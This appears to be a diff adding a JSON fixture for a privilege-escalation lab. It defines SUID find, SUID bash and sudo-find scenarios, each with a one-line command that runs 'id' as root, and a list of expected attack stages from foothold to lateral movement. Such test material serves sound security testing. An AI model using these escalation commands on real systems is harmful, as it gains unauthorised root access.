@@ -1,0 +1,20 @@
+{
+  "suid-find": {
+    "description": "SUID copy of GNU find at /usr/local/bin/find; -exec children run with euid 0.",
+    "path": "/usr/local/bin/find",
+    "privesc": "find /tmp -maxdepth 0 -exec id \\;",
+    "expect": ["map", "foothold", "privesc", "pivot", "lateral", "report"]
+  },
+  "suid-bash": {
+    "description": "SUID copy of bash at /usr/local/bin/bash; bash -p preserves euid 0.",
+    "path": "/usr/local/bin/bash",
+    "privesc": "/usr/local/bin/bash -p -c id",
+    "expect": ["map", "foothold", "privesc"]
+  },
+  "sudo-find": {
+    "description": "sudoers NOPASSWD rule for nobody on /usr/bin/find.",
+    "path": "/usr/bin/find",
+    "privesc": "sudo -n /usr/bin/find /tmp -maxdepth 0 -exec id \\;",
+    "expect": ["map", "foothold", "privesc"]
+  }
+}
